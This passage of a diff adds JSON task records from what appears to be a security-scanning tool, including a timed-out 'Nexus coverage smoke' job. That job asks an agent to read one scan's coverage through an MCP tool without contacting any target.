+                                       "company_ids":  null,
+                                       "coverage_enabled":  true,
+                                       "plan_quiet_mode":  true,
+                                       "target_gate":  false
+                                   },
+                                   {
+                                       "id":  "1",
+                                       "exploration_id":  1,
+                                       "name":  "Nexus coverage smoke",
+                                       "pinned":  false,
+                                       "description":  "Read one Nexus scan through MCP; no target traffic.",
+                                       "goal":  "[targetless] Call the Nexus MCP tool nexus_scan_coverage with scanId scan_mwswj9iz_2b453f and report its headline. Do not start any scan, do not contact any target, and do not call any other tool.",
+                                       "status":  "timeout",
+                                       "created_at":  "2026-11-24T11:45:18+07:00",
+                                       "created_unix":  1795495518,
+                                       "completed_at":  "2026-11-24T12:01:11+07:00",
+                                       "completed_unix":  1795496471,
+                                       "last_activity_unix":  1795496472,
+                                       "paused":  true,
+                                       "queued":  false,
+                                       "tokens":  {
+                                                      "input_tokens":  9120,
+                                                      "output_tokens":  942,
+                                                      "cache_read_tokens":  2384,
+                                                      "cache_write_tokens":  0
+                                                  },
+                                       "goals_total":  1,
+                                       "goals_met":  0,
+                                       "in_flight":  0,
+                                       "findings":  {
+                                                        "critical":  0,
+                                                        "high":  0,
+                                                        "medium":  0,
+                                                        "low":  0
+                                                    },
+                                       "llm_profile_ids":  [
+
+                                                           ],
+                                       "llm_rotate":  false,
+                                       "llm_failover_state":  "default",
+                                       "source_task_ids":  [
+
+                                                           ],
+                                       "company_ids":  null,
+                                       "coverage_enabled":  true,
+                                       "plan_quiet_mode":  true,
+                                       "target_gate":  false
+                                   }
+                               ]
+                 }
+}
